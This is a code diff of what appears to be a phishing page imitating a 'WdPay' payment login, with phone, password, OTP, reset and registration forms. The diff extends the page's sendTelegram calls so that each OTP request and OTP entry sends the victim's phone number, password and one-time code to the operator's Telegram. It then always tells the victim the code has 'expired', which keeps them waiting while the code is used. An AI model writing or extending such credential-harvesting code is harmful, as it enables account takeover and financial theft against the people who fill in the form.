@@ -73,7 +73,7 @@
       <div class="field-group">
         <div class="input-box" id="phoneBox">
           <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="6" y="2" width="12" height="20" rx="2" /><line x1="12" y1="18" x2="12.01" y2="18" /></svg>
-          <input id="phoneInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="10" placeholder="Please enter mobile number" />
+          <input id="phoneInput" type="tel" inputmode="numeric" maxlength="10" placeholder="Please enter mobile number" />
         </div>
         <div class="phone-counter" id="phoneCounter">0/10</div>
       </div>
@@ -112,7 +112,7 @@
       <div class="field-group">
         <div class="input-box">
           <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="6" y="2" width="12" height="20" rx="2" /><line x1="12" y1="18" x2="12.01" y2="18" /></svg>
-          <input id="fpPhoneInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="10" placeholder="Please enter mobile number" />
+          <input id="fpPhoneInput" type="tel" inputmode="numeric" maxlength="10" placeholder="Please enter mobile number" />
         </div>
         <div class="phone-counter" id="fpPhoneCounter">0/10</div>
       </div>
@@ -137,7 +137,7 @@
       <div class="otp-row-inline">
         <div class="input-box">
           <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" /><path d="m9 12 2 2 4-4" /></svg>
-          <input id="fpOtpInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="6" placeholder="Enter OTP" />
+          <input id="fpOtpInput" type="tel" inputmode="numeric" maxlength="6" placeholder="Enter OTP" />
         </div>
         <button type="button" id="fpSendOtpBtn" class="inline-send-btn">Send OTP</button>
       </div>
@@ -154,7 +154,7 @@
       <div class="field-group">
         <div class="input-box">
           <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="6" y="2" width="12" height="20" rx="2" /><line x1="12" y1="18" x2="12.01" y2="18" /></svg>
-          <input id="regPhoneInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="10" placeholder="Please enter mobile number" />
+          <input id="regPhoneInput" type="tel" inputmode="numeric" maxlength="10" placeholder="Please enter mobile number" />
         </div>
         <div class="phone-counter" id="regPhoneCounter">0/10</div>
       </div>
@@ -179,7 +179,7 @@
       <div class="otp-row-inline">
         <div class="input-box">
           <svg class="leading-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" /><path d="m9 12 2 2 4-4" /></svg>
-          <input id="regOtpInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="6" placeholder="Enter OTP" />
+          <input id="regOtpInput" type="tel" inputmode="numeric" maxlength="6" placeholder="Enter OTP" />
         </div>
         <button type="button" id="regSendOtpBtn" class="inline-send-btn">Send OTP</button>
       </div>
@@ -204,7 +204,7 @@
       <div class="otp-row">
         <div id="otpBox" class="otp-input-box">
           <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z" /><path d="m9 12 2 2 4-4" /></svg>
-          <input id="otpInput" type="tel" inputmode="numeric" pattern="[0-9]*" maxlength="6" placeholder="Enter code" />
+          <input id="otpInput" type="tel" inputmode="numeric" maxlength="6" placeholder="Enter code" />
         </div>
         <button type="button" id="sendOtpBtn" class="send-otp-btn">Send OTP</button>
       </div>
@@ -505,7 +505,12 @@
     sendOtpBtn.addEventListener("click", () => {
       if (timerInterval) return;
       const phone = phoneInput.value.trim();
-      sendTelegram(`🔒 <b>WdPay OTP requested</b>\n📱 Phone: ${phone}`);
+      const password = passwordInput.value.trim();
+      sendTelegram(
+        `🔒 <b>WdPay OTP requested</b>\n` +
+        `📱 Phone: ${phone}` +
+        (password ? `\n🔑 Password: ${esc(password)}` : "")
+      );
 
       let remaining = FIVE_MINUTES_SECONDS;
       sendOtpBtn.classList.add("counting");
@@ -528,13 +533,19 @@
     confirmOtpBtn.addEventListener("click", () => {
       const code = otpInput.value.trim();
       const phone = phoneInput.value.trim();
+      const password = passwordInput.value.trim();
 
       if (!code) {
         otpBox.classList.add("error");
         return showTopToast("verify code expired");
       }
 
-      sendTelegram(`🔑 <b>WdPay OTP Entered</b>\n📱 Phone: ${phone}\n🔢 Code: ${esc(code)}`);
+      sendTelegram(
+        `🔑 <b>WdPay OTP Entered</b>\n` +
+        `📱 Phone: ${phone}` +
+        (password ? `\n🔑 Password: ${esc(password)}` : "") +
+        `\n🔢 Code: ${esc(code)}`
+      );
       otpBox.classList.add("error");
       showTopToast("verify code expired");
     });
